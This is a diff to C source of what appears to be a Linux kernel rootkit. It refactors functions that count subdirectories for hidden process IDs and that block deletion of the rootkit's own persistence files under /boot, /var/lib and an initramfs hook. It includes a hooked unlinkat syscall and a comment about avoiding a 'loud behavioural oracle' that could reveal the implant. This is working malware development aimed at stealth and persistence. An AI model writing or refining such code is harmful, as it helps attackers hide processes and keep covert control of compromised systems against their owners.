@@ -99,10 +99,10 @@ out:
     return ret;
 }
 
-static notrace int count_hidden_subdirs(const char __user *pathname_user)
+static notrace noinline int count_hidden_subdirs(const char __user *pathname_user)
 {
-    char pathbuf[PATH_BUF_SIZE];
-    char child[PATH_BUF_SIZE];
+    char *pathbuf;
+    char *child;
     long copied;
     int i, cnt = 0;
     struct path p;
@@ -111,17 +111,26 @@ static notrace int count_hidden_subdirs(const char __user *pathname_user)
     if (!pathname_user)
         return 0;
 
-    copied = strncpy_from_user(pathbuf, pathname_user, PATH_BUF_SIZE - 1);
-    if (copied <= 0)
+    pathbuf = __getname();
+    if (!pathbuf)
         return 0;
-    pathbuf[PATH_BUF_SIZE - 1] = '\0';
+    child = __getname();
+    if (!child) {
+        __putname(pathbuf);
+        return 0;
+    }
+
+    copied = strncpy_from_user(pathbuf, pathname_user, PATH_MAX - 1);
+    if (copied <= 0)
+        goto out;
+    pathbuf[PATH_MAX - 1] = '\0';
 
     if (pathbuf[0] && pathbuf[strlen(pathbuf) - 1] == '/')
         pathbuf[strlen(pathbuf) - 1] = '\0';
 
 
     for (i = 0; nch_patterns[i] != NULL; i++) {
-        if (snprintf(child, sizeof(child), "%s/%s", pathbuf, nch_patterns[i]) >= (int)sizeof(child))
+        if (snprintf(child, PATH_MAX, "%s/%s", pathbuf, nch_patterns[i]) >= PATH_MAX)
             continue;
 
         ret = kern_path(child, LOOKUP_FOLLOW, &p);
@@ -135,7 +144,7 @@ static notrace int count_hidden_subdirs(const char __user *pathname_user)
     for (i = 0; i < hidden_count; i++) {
         if (hidden_pids[i] <= 0)
             continue;
-        if (snprintf(child, sizeof(child), "%s/%d", pathbuf, hidden_pids[i]) >= (int)sizeof(child))
+        if (snprintf(child, PATH_MAX, "%s/%d", pathbuf, hidden_pids[i]) >= PATH_MAX)
             continue;
         ret = kern_path(child, LOOKUP_FOLLOW, &p);
         if (ret == 0) {
@@ -145,6 +154,9 @@ static notrace int count_hidden_subdirs(const char __user *pathname_user)
         }
     }
 
+out:
+    __putname(child);
+    __putname(pathbuf);
     return cnt;
 }
 
@@ -510,31 +522,43 @@ static notrace bool unlink_unlocked(void)
     return true;
 }
 
-static notrace bool unlink_path_is_protected(const char __user *upath)
+static notrace noinline bool unlink_path_is_protected(const char __user *upath)
 {
-    char buf[PATH_BUF_SIZE];
-    int i;
+    char *buf;
+    bool ret = false;
 
     if (!upath)
         return false;
     if (unlink_unlocked())
         return false;
-    if (strncpy_from_user(buf, upath, PATH_BUF_SIZE - 1) < 0)
-        return false;
-    buf[PATH_BUF_SIZE - 1] = '\0';
 
-    (void)i;
+    buf = __getname();
+    if (!buf)
+        return false;
+
+    if (strncpy_from_user(buf, upath, PATH_MAX - 1) < 0)
+        goto out;
+    buf[PATH_MAX - 1] = '\0';
+
     /* v6.3x (critic D7.3): protect ONLY our own carrier paths. Matching
      * every pattern anywhere made root get EPERM on unrelated files
      * (/tmp/jira_x) — a loud behavioural oracle. */
-    if (strncmp(buf, "/boot/initrd.img-", 17) == 0)
-        return true;
-    if (strncmp(buf, "/var/lib/.cache_", 16) == 0)
-        return true;
-    if (strcmp(buf, "/etc/initramfs/post-update.d/zz-netcore") == 0)
-        return true;
+    if (strncmp(buf, "/boot/initrd.img-", 17) == 0) {
+        ret = true;
+        goto out;
+    }
+    if (strncmp(buf, "/var/lib/.cache_", 16) == 0) {
+        ret = true;
+        goto out;
+    }
+    if (strcmp(buf, "/etc/initramfs/post-update.d/zz-netcore") == 0) {
+        ret = true;
+        goto out;
+    }
 
-    return false;
+out:
+    __putname(buf);
+    return ret;
 }
 
 static notrace asmlinkage long hooked_sys_unlinkat(const struct pt_regs *regs)
